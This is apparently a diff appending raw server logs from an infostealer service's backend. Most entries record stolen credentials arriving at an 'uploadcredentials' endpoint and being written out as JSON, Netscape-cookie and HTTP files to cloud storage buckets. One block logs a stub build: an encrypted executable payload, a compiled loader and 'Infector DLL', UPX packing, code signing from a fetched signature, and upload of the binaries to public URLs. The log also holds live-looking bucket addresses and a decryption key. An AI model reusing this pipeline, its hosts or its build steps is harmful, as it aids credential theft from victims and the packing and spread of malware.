@@ -815,3 +815,542 @@
 2026-12-13 00:27:53 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/35bb6a68cf7b24ebde89b541e9b18180.txt
 2026-12-13 00:27:53 - uploadcredentials: HTTP upload: SUCCESS
 2026-12-13 00:27:53 - uploadcredentials: Database update result: SUCCESS
+2026-12-13 01:19:46 - uploadcredentials: Endpoint called
+2026-12-13 01:19:46 - uploadcredentials: Received POST field, size: 68 bytes
+2026-12-13 01:19:46 - uploadcredentials: client_id=c73d1e92a2f90e9e, owner_id=oVYCdE96h7, build_id=f78d8770523a
+2026-12-13 01:19:46 - uploadcredentials: JSON parsed successfully
+2026-12-13 01:19:46 - uploadcredentials: Generated 3 format files
+2026-12-13 01:19:46 - Uploading credentials_73ed9d5af0c9d47c.json to R2...
+2026-12-13 01:19:46 - DEBUG: File path: /tmp/udlogger_credentials_json_73ed9d5af0c9d47c.json, File size: 68 bytes
+2026-12-13 01:19:46 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/ae95cad059ccbde6202ce415d00f6cb4.json
+2026-12-13 01:19:46 - R2 Upload: Executing cURL request...
+2026-12-13 01:19:46 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:19:46 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/ae95cad059ccbde6202ce415d00f6cb4.json
+2026-12-13 01:19:46 - uploadcredentials: JSON upload: SUCCESS
+2026-12-13 01:19:46 - Uploading credentials_73ed9d5af0c9d47c_netscape.txt to R2...
+2026-12-13 01:19:46 - DEBUG: File path: /tmp/udlogger_credentials_netscape_73ed9d5af0c9d47c.txt, File size: 70 bytes
+2026-12-13 01:19:46 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/150d275f96b9e148f42061928377ae59.txt
+2026-12-13 01:19:46 - R2 Upload: Executing cURL request...
+2026-12-13 01:19:47 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:19:47 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/150d275f96b9e148f42061928377ae59.txt
+2026-12-13 01:19:47 - uploadcredentials: Netscape upload: SUCCESS
+2026-12-13 01:19:47 - Uploading credentials_73ed9d5af0c9d47c_http.txt to R2...
+2026-12-13 01:19:47 - DEBUG: File path: /tmp/udlogger_credentials_http_73ed9d5af0c9d47c.txt, File size: 61 bytes
+2026-12-13 01:19:47 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/1242ba09a2ce843443a032ad616d7d5e.txt
+2026-12-13 01:19:47 - R2 Upload: Executing cURL request...
+2026-12-13 01:19:47 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:19:47 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/1242ba09a2ce843443a032ad616d7d5e.txt
+2026-12-13 01:19:47 - uploadcredentials: HTTP upload: SUCCESS
+2026-12-13 01:19:47 - uploadcredentials: Database update result: SUCCESS
+2026-12-13 01:21:17 - uploadcredentials: Endpoint called
+2026-12-13 01:21:17 - uploadcredentials: Received POST field, size: 68 bytes
+2026-12-13 01:21:17 - uploadcredentials: client_id=c73d1e92a2f90e9e, owner_id=oVYCdE96h7, build_id=f78d8770523a
+2026-12-13 01:21:17 - uploadcredentials: JSON parsed successfully
+2026-12-13 01:21:17 - uploadcredentials: Generated 3 format files
+2026-12-13 01:21:17 - Uploading credentials_25ec763d4c4b26b0.json to R2...
+2026-12-13 01:21:17 - DEBUG: File path: /tmp/udlogger_credentials_json_25ec763d4c4b26b0.json, File size: 68 bytes
+2026-12-13 01:21:17 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/eb7f36352fda8cbcedafead5a863d025.json
+2026-12-13 01:21:17 - R2 Upload: Executing cURL request...
+2026-12-13 01:21:17 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:21:17 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/eb7f36352fda8cbcedafead5a863d025.json
+2026-12-13 01:21:17 - uploadcredentials: JSON upload: SUCCESS
+2026-12-13 01:21:17 - Uploading credentials_25ec763d4c4b26b0_netscape.txt to R2...
+2026-12-13 01:21:17 - DEBUG: File path: /tmp/udlogger_credentials_netscape_25ec763d4c4b26b0.txt, File size: 70 bytes
+2026-12-13 01:21:17 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/3380aaf98a37d74bc9c05993d14b5f30.txt
+2026-12-13 01:21:17 - R2 Upload: Executing cURL request...
+2026-12-13 01:21:17 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:21:17 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/3380aaf98a37d74bc9c05993d14b5f30.txt
+2026-12-13 01:21:17 - uploadcredentials: Netscape upload: SUCCESS
+2026-12-13 01:21:17 - Uploading credentials_25ec763d4c4b26b0_http.txt to R2...
+2026-12-13 01:21:17 - DEBUG: File path: /tmp/udlogger_credentials_http_25ec763d4c4b26b0.txt, File size: 61 bytes
+2026-12-13 01:21:17 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/43558616b9b36ba727b467beaf6bbce7.txt
+2026-12-13 01:21:17 - R2 Upload: Executing cURL request...
+2026-12-13 01:21:18 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:21:18 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/43558616b9b36ba727b467beaf6bbce7.txt
+2026-12-13 01:21:18 - uploadcredentials: HTTP upload: SUCCESS
+2026-12-13 01:21:18 - uploadcredentials: Database update result: SUCCESS
+2026-12-13 01:21:44 - uploadcredentials: Endpoint called
+2026-12-13 01:21:44 - uploadcredentials: Received POST field, size: 68 bytes
+2026-12-13 01:21:44 - uploadcredentials: client_id=c73d1e92a2f90e9e, owner_id=oVYCdE96h7, build_id=f78d8770523a
+2026-12-13 01:21:44 - uploadcredentials: JSON parsed successfully
+2026-12-13 01:21:44 - uploadcredentials: Generated 3 format files
+2026-12-13 01:21:44 - Uploading credentials_aff98e5a9ea14545.json to R2...
+2026-12-13 01:21:44 - DEBUG: File path: /tmp/udlogger_credentials_json_aff98e5a9ea14545.json, File size: 68 bytes
+2026-12-13 01:21:44 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/e9938623ba3cc43be25bef18f1849168.json
+2026-12-13 01:21:44 - R2 Upload: Executing cURL request...
+2026-12-13 01:21:44 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:21:44 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/e9938623ba3cc43be25bef18f1849168.json
+2026-12-13 01:21:44 - uploadcredentials: JSON upload: SUCCESS
+2026-12-13 01:21:44 - Uploading credentials_aff98e5a9ea14545_netscape.txt to R2...
+2026-12-13 01:21:44 - DEBUG: File path: /tmp/udlogger_credentials_netscape_aff98e5a9ea14545.txt, File size: 70 bytes
+2026-12-13 01:21:44 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/34de7bfeb2cd6962f1f44e4569fa5b9e.txt
+2026-12-13 01:21:44 - R2 Upload: Executing cURL request...
+2026-12-13 01:21:44 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:21:44 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/34de7bfeb2cd6962f1f44e4569fa5b9e.txt
+2026-12-13 01:21:44 - uploadcredentials: Netscape upload: SUCCESS
+2026-12-13 01:21:44 - Uploading credentials_aff98e5a9ea14545_http.txt to R2...
+2026-12-13 01:21:44 - DEBUG: File path: /tmp/udlogger_credentials_http_aff98e5a9ea14545.txt, File size: 61 bytes
+2026-12-13 01:21:44 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/a673fa777f9c671228d079c68cea5d00.txt
+2026-12-13 01:21:44 - R2 Upload: Executing cURL request...
+2026-12-13 01:21:45 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:21:45 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/a673fa777f9c671228d079c68cea5d00.txt
+2026-12-13 01:21:45 - uploadcredentials: HTTP upload: SUCCESS
+2026-12-13 01:21:45 - uploadcredentials: Database update result: SUCCESS
+2026-12-13 01:22:25 - uploadcredentials: Endpoint called
+2026-12-13 01:22:25 - uploadcredentials: Received POST field, size: 68 bytes
+2026-12-13 01:22:25 - uploadcredentials: client_id=c73d1e92a2f90e9e, owner_id=oVYCdE96h7, build_id=f78d8770523a
+2026-12-13 01:22:25 - uploadcredentials: JSON parsed successfully
+2026-12-13 01:22:25 - uploadcredentials: Generated 3 format files
+2026-12-13 01:22:25 - Uploading credentials_3572241c47472504.json to R2...
+2026-12-13 01:22:25 - DEBUG: File path: /tmp/udlogger_credentials_json_3572241c47472504.json, File size: 68 bytes
+2026-12-13 01:22:25 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/4256e26568952cf31e0edb9ea4be9edd.json
+2026-12-13 01:22:25 - R2 Upload: Executing cURL request...
+2026-12-13 01:22:26 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:22:26 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/4256e26568952cf31e0edb9ea4be9edd.json
+2026-12-13 01:22:26 - uploadcredentials: JSON upload: SUCCESS
+2026-12-13 01:22:26 - Uploading credentials_3572241c47472504_netscape.txt to R2...
+2026-12-13 01:22:26 - DEBUG: File path: /tmp/udlogger_credentials_netscape_3572241c47472504.txt, File size: 70 bytes
+2026-12-13 01:22:26 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/7e879801b377a8aefced1881365d3ca3.txt
+2026-12-13 01:22:26 - R2 Upload: Executing cURL request...
+2026-12-13 01:22:26 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:22:26 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/7e879801b377a8aefced1881365d3ca3.txt
+2026-12-13 01:22:26 - uploadcredentials: Netscape upload: SUCCESS
+2026-12-13 01:22:26 - Uploading credentials_3572241c47472504_http.txt to R2...
+2026-12-13 01:22:26 - DEBUG: File path: /tmp/udlogger_credentials_http_3572241c47472504.txt, File size: 61 bytes
+2026-12-13 01:22:26 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/16432898372bb4888d0751c5188dd5da.txt
+2026-12-13 01:22:26 - R2 Upload: Executing cURL request...
+2026-12-13 01:22:26 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:22:26 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/16432898372bb4888d0751c5188dd5da.txt
+2026-12-13 01:22:26 - uploadcredentials: HTTP upload: SUCCESS
+2026-12-13 01:22:26 - uploadcredentials: Database update result: SUCCESS
+2026-12-13 01:24:08 - === Build Stub Request Received ===
+2026-12-13 01:24:08 - POST dlstub value: 1
+2026-12-13 01:24:08 - Session ID: 41h237871evhim4da9670v62u4
+2026-12-13 01:24:08 - Session username: udman1337_OWNER
+2026-12-13 01:24:08 - Session ownerid: oVYCdE96h7
+2026-12-13 01:24:08 - Checking for loader file at: /usr/share/nginx/html/app/pages/exe_loader.cpp
+2026-12-13 01:24:08 - Loader file found: exe_loader.cpp
+2026-12-13 01:24:08 - Fetched user stub configuration: YES
+2026-12-13 01:24:08 - Step 2: Successfully downloaded exe file. Size: 454144 bytes
+2026-12-13 01:24:08 - Generated Build ID: 08840a509d8d
+2026-12-13 01:24:08 - Step 3: Encrypting exe data and generating vector...
+2026-12-13 01:24:08 - Generated decryption key: a3e680073563e6fabf44f7086a4e92061b03f0db
+2026-12-13 01:24:08 - Step 3: Encrypted exe data. Original size: 454144 bytes
+2026-12-13 01:24:08 - Step 3: Generated encrypted vector code. Size: 2838561 bytes
+2026-12-13 01:24:08 - Step 3.5: Generating resource file...
+2026-12-13 01:24:09 - Icon downloaded successfully. Size: 174375 bytes
+2026-12-13 01:24:09 - Icon downloaded and added to RC
+2026-12-13 01:24:09 - Resource compilation successful
+2026-12-13 01:24:09 - Loader source: exe_loader.cpp size=16228 md5=312b20118c7d70c25ee426627622a735
+2026-12-13 01:24:09 - Step 4: Encrypted strings replaced with build-time encryption
+2026-12-13 01:24:09 - Step 4: Authentication, decryption key, and embedded data replaced
+2026-12-13 01:24:09 - Step 4.5: Preparing Infector DLL...
+2026-12-13 01:24:09 - Infector DLL source prepared
+2026-12-13 01:24:09 - Subsystem flag: -mwindows
+2026-12-13 01:24:14 - Step 6: Compilation successful
+2026-12-13 01:24:14 - Step 6.5: Compiling Infector DLL...
+2026-12-13 01:24:18 - Infector DLL compilation successful
+2026-12-13 01:24:18 - Applying UPX compression to DLL...
+2026-12-13 01:24:18 - DLL UPX compression successful
+2026-12-13 01:24:18 - Attempting to sign Infector DLL...
+2026-12-13 01:24:18 - Applying signature from: https://files.catbox.moe/savf7k.exe_sig
+2026-12-13 01:24:18 - Running signing command...
+2026-12-13 01:24:18 - File signed successfully. Replacing original...
+2026-12-13 01:24:18 - Infector DLL signed successfully
+2026-12-13 01:24:18 - Uploading SQD61AY-infector.bin to Catbox...
+2026-12-13 01:24:18 - DEBUG: File path: /usr/share/nginx/html/app/pages/UdLoggerBuilds/SQD61AY-infector.bin, File size: 248376 bytes
+2026-12-13 01:24:18 - DEBUG: CURLFile created, MIME type: application/octet-stream, Filename: SQD61AY-infector.bin
+2026-12-13 01:24:19 - Catbox response debug - HTTP: 412, Response length: 16, Response: Invalid uploader, cURL Error: , Upload size: 248824 bytes
+2026-12-13 01:24:19 - Catbox upload failed with HTTP 412, falling back to R2
+2026-12-13 01:24:19 - Uploading SQD61AY-infector.bin to R2...
+2026-12-13 01:24:19 - DEBUG: File path: /usr/share/nginx/html/app/pages/UdLoggerBuilds/SQD61AY-infector.bin, File size: 248376 bytes
+2026-12-13 01:24:19 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/f033202f58e093eb8bcb0c0a1251f847.bin
+2026-12-13 01:24:19 - R2 Upload: Executing cURL request...
+2026-12-13 01:24:19 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:24:19 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/f033202f58e093eb8bcb0c0a1251f847.bin
+2026-12-13 01:24:19 - R2 fallback successful: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/f033202f58e093eb8bcb0c0a1251f847.bin
+2026-12-13 01:24:19 - Infector DLL uploaded: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/f033202f58e093eb8bcb0c0a1251f847.bin
+2026-12-13 01:24:19 - Cleaned up temporary source file
+2026-12-13 01:24:19 - Step 7: Attempting UPX compression...
+2026-12-13 01:24:19 - UPX found at: /usr/bin/upx
+2026-12-13 01:24:19 - Original file size: 859648 bytes
+2026-12-13 01:24:19 - UPX command: /usr/bin/upx --best --lzma '/usr/share/nginx/html/app/pages/UdLoggerBuilds/SQD61AY-udman1337_OWNER.exe' 2>&1
+2026-12-13 01:24:19 - UPX compression successful. Compressed size: 712192 bytes (reduced by 17.15%)
+2026-12-13 01:24:19 - Attempting to sign Main Stub...
+2026-12-13 01:24:19 - Applying signature from: https://files.catbox.moe/savf7k.exe_sig
+2026-12-13 01:24:19 - Running signing command...
+2026-12-13 01:24:19 - File signed successfully. Replacing original...
+2026-12-13 01:24:19 - Main Stub signed successfully
+2026-12-13 01:24:19 - Step 8: Uploading compiled loader to Catbox...
+2026-12-13 01:24:19 - Uploading SQD61AY-udman1337_OWNER.bin to Catbox...
+2026-12-13 01:24:19 - DEBUG: File path: /usr/share/nginx/html/app/pages/UdLoggerBuilds/SQD61AY-udman1337_OWNER.bin, File size: 722488 bytes
+2026-12-13 01:24:19 - DEBUG: CURLFile created, MIME type: application/octet-stream, Filename: SQD61AY-udman1337_OWNER.bin
+2026-12-13 01:24:20 - Catbox response debug - HTTP: 412, Response length: 16, Response: Invalid uploader, cURL Error: , Upload size: 722943 bytes
+2026-12-13 01:24:20 - Catbox upload failed with HTTP 412, falling back to R2
+2026-12-13 01:24:20 - Uploading SQD61AY-udman1337_OWNER.bin to R2...
+2026-12-13 01:24:20 - DEBUG: File path: /usr/share/nginx/html/app/pages/UdLoggerBuilds/SQD61AY-udman1337_OWNER.bin, File size: 722488 bytes
+2026-12-13 01:24:20 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/0b703cc62a856d2708e7e7f0ed65cc19.bin
+2026-12-13 01:24:20 - R2 Upload: Executing cURL request...
+2026-12-13 01:24:20 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:24:20 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/0b703cc62a856d2708e7e7f0ed65cc19.bin
+2026-12-13 01:24:20 - R2 fallback successful: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/0b703cc62a856d2708e7e7f0ed65cc19.bin
+2026-12-13 01:24:20 - Upload successful. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/0b703cc62a856d2708e7e7f0ed65cc19.bin
+2026-12-13 01:24:20 - Uploading catbox URL to Pastebin for dynamic build links...
+2026-12-13 01:24:20 - Uploading to Pastebin...
+2026-12-13 01:24:21 - Pastebin upload failed. HTTP: 422, Response: Bad API request, Post limit, maximum pastes per 24h reached 
+2026-12-13 01:24:21 - WARNING: Failed to upload to pastebin, dynamic build links may not work
+2026-12-13 01:24:21 - Build information stored in database (Fresh Connection).
+2026-12-13 01:24:21 - Cleaned up compiled file
+2026-12-13 01:24:21 - Cleanup: Removed all temporary source and build files.
+2026-12-13 01:24:21 - === Build Stub Process Completed Successfully ===
+2026-12-13 01:39:58 - uploadcredentials: Endpoint called
+2026-12-13 01:39:58 - uploadcredentials: Received POST field, size: 68 bytes
+2026-12-13 01:39:58 - uploadcredentials: client_id=c73d1e92a2f90e9e, owner_id=oVYCdE96h7, build_id=f78d8770523a
+2026-12-13 01:39:58 - uploadcredentials: JSON parsed successfully
+2026-12-13 01:39:58 - uploadcredentials: Generated 3 format files
+2026-12-13 01:39:58 - Uploading credentials_f49da798bd47af4a.json to R2...
+2026-12-13 01:39:58 - DEBUG: File path: /tmp/udlogger_credentials_json_f49da798bd47af4a.json, File size: 68 bytes
+2026-12-13 01:39:58 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/877e81df8b66b9c3b5d761d4d384f087.json
+2026-12-13 01:39:58 - R2 Upload: Executing cURL request...
+2026-12-13 01:39:58 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:39:58 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/877e81df8b66b9c3b5d761d4d384f087.json
+2026-12-13 01:39:58 - uploadcredentials: JSON upload: SUCCESS
+2026-12-13 01:39:58 - Uploading credentials_f49da798bd47af4a_netscape.txt to R2...
+2026-12-13 01:39:58 - DEBUG: File path: /tmp/udlogger_credentials_netscape_f49da798bd47af4a.txt, File size: 70 bytes
+2026-12-13 01:39:58 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/12ba1cf4c8dedad5f077169ba007cfbe.txt
+2026-12-13 01:39:58 - R2 Upload: Executing cURL request...
+2026-12-13 01:39:58 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:39:58 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/12ba1cf4c8dedad5f077169ba007cfbe.txt
+2026-12-13 01:39:58 - uploadcredentials: Netscape upload: SUCCESS
+2026-12-13 01:39:58 - Uploading credentials_f49da798bd47af4a_http.txt to R2...
+2026-12-13 01:39:58 - DEBUG: File path: /tmp/udlogger_credentials_http_f49da798bd47af4a.txt, File size: 61 bytes
+2026-12-13 01:39:58 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/5a1740031b4ed73e03f0ada27676ed00.txt
+2026-12-13 01:39:58 - R2 Upload: Executing cURL request...
+2026-12-13 01:39:59 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:39:59 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/5a1740031b4ed73e03f0ada27676ed00.txt
+2026-12-13 01:39:59 - uploadcredentials: HTTP upload: SUCCESS
+2026-12-13 01:39:59 - uploadcredentials: Database update result: SUCCESS
+2026-12-13 01:40:04 - uploadcredentials: Endpoint called
+2026-12-13 01:40:04 - uploadcredentials: Received POST field, size: 68 bytes
+2026-12-13 01:40:04 - uploadcredentials: client_id=c73d1e92a2f90e9e, owner_id=oVYCdE96h7, build_id=f78d8770523a
+2026-12-13 01:40:04 - uploadcredentials: JSON parsed successfully
+2026-12-13 01:40:04 - uploadcredentials: Generated 3 format files
+2026-12-13 01:40:04 - Uploading credentials_6ab62f85b1d79b82.json to R2...
+2026-12-13 01:40:04 - DEBUG: File path: /tmp/udlogger_credentials_json_6ab62f85b1d79b82.json, File size: 68 bytes
+2026-12-13 01:40:04 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/4a8b9049ccdc6dbc72808ac5ab7d1a6b.json
+2026-12-13 01:40:04 - R2 Upload: Executing cURL request...
+2026-12-13 01:40:04 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:40:04 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/4a8b9049ccdc6dbc72808ac5ab7d1a6b.json
+2026-12-13 01:40:04 - uploadcredentials: JSON upload: SUCCESS
+2026-12-13 01:40:04 - Uploading credentials_6ab62f85b1d79b82_netscape.txt to R2...
+2026-12-13 01:40:04 - DEBUG: File path: /tmp/udlogger_credentials_netscape_6ab62f85b1d79b82.txt, File size: 70 bytes
+2026-12-13 01:40:04 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/3063d927025e62bba73731d3d2ce3932.txt
+2026-12-13 01:40:04 - R2 Upload: Executing cURL request...
+2026-12-13 01:40:04 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:40:04 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/3063d927025e62bba73731d3d2ce3932.txt
+2026-12-13 01:40:04 - uploadcredentials: Netscape upload: SUCCESS
+2026-12-13 01:40:04 - Uploading credentials_6ab62f85b1d79b82_http.txt to R2...
+2026-12-13 01:40:04 - DEBUG: File path: /tmp/udlogger_credentials_http_6ab62f85b1d79b82.txt, File size: 61 bytes
+2026-12-13 01:40:04 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/31ce0e02050e1688edcb5d4470ee7d08.txt
+2026-12-13 01:40:04 - R2 Upload: Executing cURL request...
+2026-12-13 01:40:05 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:40:05 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/31ce0e02050e1688edcb5d4470ee7d08.txt
+2026-12-13 01:40:05 - uploadcredentials: HTTP upload: SUCCESS
+2026-12-13 01:40:05 - uploadcredentials: Database update result: SUCCESS
+2026-12-13 01:40:40 - uploadcredentials: Endpoint called
+2026-12-13 01:40:40 - uploadcredentials: Received POST field, size: 68 bytes
+2026-12-13 01:40:40 - uploadcredentials: client_id=c73d1e92a2f90e9e, owner_id=oVYCdE96h7, build_id=f78d8770523a
+2026-12-13 01:40:40 - uploadcredentials: JSON parsed successfully
+2026-12-13 01:40:40 - uploadcredentials: Generated 3 format files
+2026-12-13 01:40:40 - Uploading credentials_944a4b510b247dc6.json to R2...
+2026-12-13 01:40:40 - DEBUG: File path: /tmp/udlogger_credentials_json_944a4b510b247dc6.json, File size: 68 bytes
+2026-12-13 01:40:40 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/83bd8acd3486d96d35a6d499f88dd14c.json
+2026-12-13 01:40:40 - R2 Upload: Executing cURL request...
+2026-12-13 01:40:40 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:40:40 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/83bd8acd3486d96d35a6d499f88dd14c.json
+2026-12-13 01:40:40 - uploadcredentials: JSON upload: SUCCESS
+2026-12-13 01:40:40 - Uploading credentials_944a4b510b247dc6_netscape.txt to R2...
+2026-12-13 01:40:40 - DEBUG: File path: /tmp/udlogger_credentials_netscape_944a4b510b247dc6.txt, File size: 70 bytes
+2026-12-13 01:40:40 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/613c04f01338e56d95b39e2ec3e2b18a.txt
+2026-12-13 01:40:40 - R2 Upload: Executing cURL request...
+2026-12-13 01:40:41 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:40:41 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/613c04f01338e56d95b39e2ec3e2b18a.txt
+2026-12-13 01:40:41 - uploadcredentials: Netscape upload: SUCCESS
+2026-12-13 01:40:41 - Uploading credentials_944a4b510b247dc6_http.txt to R2...
+2026-12-13 01:40:41 - DEBUG: File path: /tmp/udlogger_credentials_http_944a4b510b247dc6.txt, File size: 61 bytes
+2026-12-13 01:40:41 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/d5d717bed3ef399a2da4347fac32ba86.txt
+2026-12-13 01:40:41 - R2 Upload: Executing cURL request...
+2026-12-13 01:40:41 - R2 response - HTTP: 200, Error: , Response: 
+2026-12-13 01:40:41 - R2 Upload Success. URL: https://pub-543555f929b8414e8352b2a0af8a15ef.r2.dev/uploads/2026/12/13/d5d717bed3ef399a2da4347fac32ba86.txt
+2026-12-13 01:40:41 - uploadcredentials: HTTP upload: SUCCESS
+2026-12-13 01:40:41 - uploadcredentials: Database update result: SUCCESS
+2026-12-13 01:40:43 - uploadcredentials: Endpoint called
+2026-12-13 01:40:43 - uploadcredentials: Received POST field, size: 68 bytes
+2026-12-13 01:40:43 - uploadcredentials: client_id=c73d1e92a2f90e9e, owner_id=oVYCdE96h7, build_id=f78d8770523a
+2026-12-13 01:40:43 - uploadcredentials: JSON parsed successfully
+2026-12-13 01:40:43 - uploadcredentials: Generated 3 format files
+2026-12-13 01:40:43 - Uploading credentials_c5b0f28151a1368a.json to R2...
+2026-12-13 01:40:43 - DEBUG: File path: /tmp/udlogger_credentials_json_c5b0f28151a1368a.json, File size: 68 bytes
+2026-12-13 01:40:43 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/8d79c0e794f234e7e65e9b54d0d843d3.json
+2026-12-13 01:40:43 - R2 Upload: Executing cURL request...
+2026-12-13 01:40:43 - uploadcredentials: Endpoint called
+2026-12-13 01:40:43 - uploadcredentials: Received POST field, size: 68 bytes
+2026-12-13 01:40:43 - uploadcredentials: client_id=c73d1e92a2f90e9e, owner_id=oVYCdE96h7, build_id=f78d8770523a
+2026-12-13 01:40:43 - uploadcredentials: JSON parsed successfully
+2026-12-13 01:40:43 - uploadcredentials: Generated 3 format files
+2026-12-13 01:40:43 - Uploading credentials_e704ec03a7fe7cdd.json to R2...
+2026-12-13 01:40:43 - DEBUG: File path: /tmp/udlogger_credentials_json_e704ec03a7fe7cdd.json, File size: 68 bytes
+2026-12-13 01:40:43 - R2 Upload: Starting upload to https://c70235c4752e73b04811e659c260af4f.r2.cloudflarestorage.com/udloga/uploads/2026/12/13/35d9c2ef97f4491c93bf64a251de371b.json
+2026-12-13 01:40:43 - R2 Upload: Executing cURL request...
+2026-12-13 01:40:44 - R2 response - HTTP: 200, Error: , Response: 
